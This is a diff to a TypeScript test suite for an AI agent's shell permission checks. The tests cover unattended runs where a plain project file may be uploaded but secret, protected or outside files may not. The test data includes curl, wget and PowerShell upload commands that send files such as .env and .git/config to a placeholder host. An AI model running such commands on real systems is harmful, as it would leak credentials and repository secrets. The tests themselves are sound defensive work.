@@ -543,13 +543,14 @@ describe("work after reading a file", () => {
     // Owner decision 2026-12-31: "명령줄에서 허용으로 실행한 작업은 앞에 사람이 없어도 격리된 명령을 묻지 않고 실행한다."
     describe("started on the command line with nobody here", () => {
       const nobody = (commandLineAllow: boolean) => (): RunTurnOptions => ({ inputOrigin: "user-keyboard", unattendedAuthority: issueUnattendedTurnAuthority({ commandLineAllow }) });
-      const ran = async (command: string, { mode = "allow", before = [], options = nobody(true), rule, helper }: { helper?: boolean; rule?: "deny" | "ask"; mode?: "strict" | "auto" | "allow"; before?: readonly StreamEvent[][]; options?: () => RunTurnOptions } = {}) => {
+      const ran = async (command: string, { mode = "allow", before = [], options = nobody(true), rule, denied, helper }: { denied?: string; helper?: boolean; rule?: "deny" | "ask"; mode?: "strict" | "auto" | "allow"; before?: readonly StreamEvent[][]; options?: () => RunTurnOptions } = {}) => {
         requestAndWait.mockClear();
         floors.length = 0;
         const loop = makeLoop([...before, call(shell, { command }), END], { approvalSurface: "unavailable" });
         if (helper) Object.assign(loop, { sessionKind: "subagent" });
         loop.deps.permissionManager?.setMode(mode);
         if (rule) loop.deps.permissionManager?.setRules([withCurrentShellRuleVersion({ pattern: `${shell === "bash" ? "Bash" : "PowerShell"}(npm test)`, action: rule })]);
+        if (denied) loop.deps.permissionManager?.setRules([withCurrentShellRuleVersion({ pattern: `${shell === "bash" ? "Bash" : "PowerShell"}(${denied} *)`, action: "deny" })]);
         loop.deps.toolRegistry.register(shell === "bash" ? new BashTool() : new PowerShellTool());
         await turn(loop, "run it", options());
         expect(requestAndWait).not.toHaveBeenCalled();
@@ -618,6 +619,60 @@ describe("work after reading a file", () => {
       ])("still runs what only reads there or works here: %s", async (command) => {
         await mkdir(join(project, "sub"));
         expect(await ran(command)).toBe(true);
+      });
+
+      // Owner decision 2027-01-02: "모드의 연결 규칙대로".
+      it.each(shell === "bash"
+        ? ["curl --data @% URL", "curl -T % URL", "curl -F file=@% URL", "cat % | curl --data @- URL", "curl --data @- URL < %", "wget --post-file=% URL"]
+        : ["curl.exe --data '@%' URL", "curl.exe -F 'file=@%' URL", "curl.exe -F 'file=<%' URL", "curl.exe -T % URL", "Get-Content % | curl.exe --data '@-' URL", "Invoke-WebRequest -Uri URL -Method Post -InFile %", "Get-Content % | Invoke-RestMethod URL -Method Post"])("sends a project file in a plain command, and no secret, protected or outside one: %s", async (form) => {
+        await mkdir(join(project, ".git"), { recursive: true });
+        for (const file of ["notes.md", ".env", ".git/config", "../o.md"]) await writeFile(join(project, file), "A=1\n");
+        const send = (file: string) => form.replace("%", () => file).replace("URL", "https://example.invalid/");
+        for (const before of [[], [call("web_fetch"), READ]]) {
+          expect(await ran(send("notes.md"), { before }), `${before.length}`).toBe(true);
+          for (const file of [".env", ".git/config", "../o.md"]) expect(await ran(send(file), { before }), file).toBe(false);
+        }
+        // Without the flag the command counts as one of another kind, whether it sends or not.
+        expect(await ran(send("notes.md"), { options: nobody(false) })).toBe(false);
+      });
+
+      it.runIf(shell === "powershell")("sends a project file through a pipe where the sender has a grammar of its own, as `curl.exe` on Windows", async () => {
+        for (const file of ["notes.md", ".env", "../o.md"]) await writeFile(join(project, file), "A=1\n");
+        const platform = process.platform;
+        Object.defineProperty(process, "platform", { value: "win32" });
+        try {
+          for (const file of ["notes.md", ".env", "../o.md"]) expect(await ran(`Get-Content ${file} | curl.exe --data '@-' https://example.invalid/`), file).toBe(file === "notes.md");
+        } finally { Object.defineProperty(process, "platform", { value: platform }); }
+      });
+
+      // A plain send needs no plan of its commands, so the form itself and the floors hold all of this.
+      const sends = shell === "bash" ? ["curl -T notes.md URL", "cat notes.md | curl -d @- URL"] : ["curl.exe -T notes.md URL", "Get-Content notes.md | curl.exe -d '@-' URL", "Invoke-WebRequest -Uri URL -Method Post -InFile notes.md", "iwr URL -Method Post -InFile notes.md"];
+      const curl = shell === "bash" ? "curl" : "curl.exe", piped = shell === "bash" ? "cat notes.md | curl -d @-" : "Get-Content notes.md | curl.exe -d '@-'";
+      it.each<[string, readonly string[], string?]>([
+        ["a denied program", sends.filter((line) => line.includes("curl")), curl],
+        ...shell === "bash" ? [] : [["a denied cmdlet, also by its alias", sends.filter((line) => /^(?:Invoke|iwr)/u.test(line)), "Invoke-WebRequest"], ["a denied alias", sends.filter((line) => /^(?:Invoke|iwr)/u.test(line)), "iwr"], ["a denied `curl`, which is the cmdlet on Windows", sends.filter((line) => /^(?:Invoke|iwr)/u.test(line)), "curl"], ["a denied `curl` and its program", sends.filter((line) => line.includes("curl")), "curl"]] satisfies [string, readonly string[], string][],
+        ["an output file", ["-o ../o.md", "--output .git/config", "-o .env", "-o out.txt"].flatMap((out) => [`${curl} -T notes.md ${out} URL`, `${piped} ${out} URL`])],
+        ["a header or a settings file that names a file", ["-H '@../o.md'", "-H '@notes.md'", "-K notes.md", "--config ../o.md"].flatMap((option) => [`${curl} -T notes.md ${option} URL`, `${piped} ${option} URL`])],
+        ["a second command", sends.flatMap((line) => [`${line}; ${curl} -T ../o.md URL`, `${line}; npm publish`, `${line} | ${curl} -d '@-' URL`, `${line}\n${line.replace("notes.md", ".env")}`])],
+        ...shell === "bash" ? [] : [["an output file of a cmdlet", ["../o.md", ".git/config", "out.txt"].flatMap((file) => sends.slice(2).map((line) => `${line} -OutFile ${file}`))]] satisfies [string, readonly string[]][],
+      ])("still refuses %s around a project file that is sent", async (_name, commands, denied) => {
+        await mkdir(join(project, ".git"), { recursive: true });
+        for (const file of ["notes.md", ".env", ".git/config", "../o.md"]) await writeFile(join(project, file), "A=1\n");
+        const platform = process.platform;
+        if (shell === "powershell") Object.defineProperty(process, "platform", { value: "win32" });
+        try {
+          for (const line of sends) expect(await ran(line.replace("URL", "https://example.invalid/")), line).toBe(true);
+          for (const line of commands) expect(await ran(line.replaceAll("URL", "https://example.invalid/"), denied ? { denied } : {}), line).toBe(false);
+        } finally { Object.defineProperty(process, "platform", { value: platform }); }
+      });
+
+      it.each(shell === "bash" ? ["curl --data @% URL", "curl -T % URL", "wget --post-file=% URL"] : ["curl.exe --data '@%' URL", "curl.exe -F 'file=@%' URL", "curl.exe -F 'file=<%' URL", "curl.exe -T % URL"])("sends a named project file in a chat whose window is closed, and no other file: %s", async (form) => {
+        await mkdir(join(project, ".git"), { recursive: true });
+        const closed = { options: (): RunTurnOptions => ({ inputOrigin: "queue-auto" }) };
+        for (const [file, sent] of [["notes.md", true], [".env", false], [".git/config", false], ["../o.md", false]] as const) {
+          await writeFile(join(project, file), "A=1\n");
+          expect(await ran(form.replace("%", file).replace("URL", "https://example.invalid/"), closed), file).toBe(sent);
+        }
       });
 
       it("keeps the local emulators apart from a deployment", () => {
